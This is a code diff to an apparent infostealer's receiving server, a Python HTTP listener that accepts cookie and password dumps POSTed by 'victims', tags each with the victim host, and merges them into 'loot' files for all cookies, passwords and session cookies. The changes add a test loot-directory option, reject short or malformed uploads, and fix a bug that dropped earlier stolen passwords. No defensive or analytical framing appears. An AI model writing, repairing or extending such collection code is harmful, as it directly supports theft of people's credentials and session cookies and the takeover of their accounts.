@@ -53,6 +53,7 @@ TELEGRAM = None  # "bot_token:chat_id"
 DISCORD = None  # Webhook URL
 TLS_CERT = None
 TLS_KEY = None
+LOOT_DIR = None  # selftest override, keeps the real loot/ collection untouched
 
 args = sys.argv[1:]
 i = 0
@@ -64,6 +65,8 @@ while i < len(args):
         DISCORD = args[i + 1]; i += 2
     elif a == "--bind" and i + 1 < len(args):
         BIND = args[i + 1]; i += 2
+    elif a == "--loot" and i + 1 < len(args):
+        LOOT_DIR = args[i + 1]; i += 2
     elif a == "--tls-cert" and i + 1 < len(args):
         TLS_CERT = args[i + 1]; i += 2
     elif a == "--tls-key" and i + 1 < len(args):
@@ -72,6 +75,17 @@ while i < len(args):
         PORT = int(a); i += 1
     else:
         i += 1
+
+if LOOT_DIR:
+    LOOT = LOOT_DIR
+    os.makedirs(LOOT, exist_ok=True)
+    JLOG = loglib.JsonLogger(os.path.join(LOOT, "listener.jsonl"))
+    JSONF = os.path.join(LOOT, "all_cookies.json")
+    TXTF = os.path.join(LOOT, "all_cookies.txt")
+    PWD_JSONF = os.path.join(LOOT, "passwords.json")
+    PWD_TXTF = os.path.join(LOOT, "passwords.txt")
+    SESS_JSONF = os.path.join(LOOT, "session_cookies.json")
+    SESS_TXTF = os.path.join(LOOT, "session_cookies.txt")
 
 if bool(TLS_CERT) != bool(TLS_KEY):
     sys.exit("[-] --tls-cert and --tls-key must be given together")
@@ -359,6 +373,12 @@ class Handler(BaseHTTPRequestHandler):
             print("[-] rejected POST with bad Content-Length: %d" % length)
             return
         body = self.rfile.read(length) if length > 0 else b"[]"
+        if length > 0 and len(body) != length:
+            self.send_response(400)
+            self.end_headers()
+            self.wfile.write(b"short body")
+            print("[-] rejected POST: declared %d bytes, received %d" % (length, len(body)))
+            return
         try:
             payload = json.loads(body.decode("utf-8", "replace"))
         except Exception as ex:
@@ -380,9 +400,12 @@ class Handler(BaseHTTPRequestHandler):
             cookies = [cookies]
         cookies = [c for c in cookies if isinstance(c, dict) and c.get("name")]
         if not cookies:
-            self.send_response(200)
+            # A bare empty list is a valid empty dump from the payload; a dict
+            # without records is a malformed envelope and must not be written.
+            status = 200 if isinstance(payload, list) else 400
+            self.send_response(status)
             self.end_headers()
-            self.wfile.write(b"ok")
+            self.wfile.write(b"ok" if status == 200 else b"no cookie rows")
             return
 
         # Attribute this dump to the victim that sent it (payload sends the
@@ -393,7 +416,9 @@ class Handler(BaseHTTPRequestHandler):
             c["_host"] = victim
 
         # Merge with existing collection
-        old = load_existing()
+        # Passwords are filtered out of all_cookies.json before it is written,
+        # so fold them back in or a later POST silently drops earlier ones.
+        old = load_existing() + load_json(PWD_JSONF)
         alls = merge(old, cookies)
 
         # Split into categories
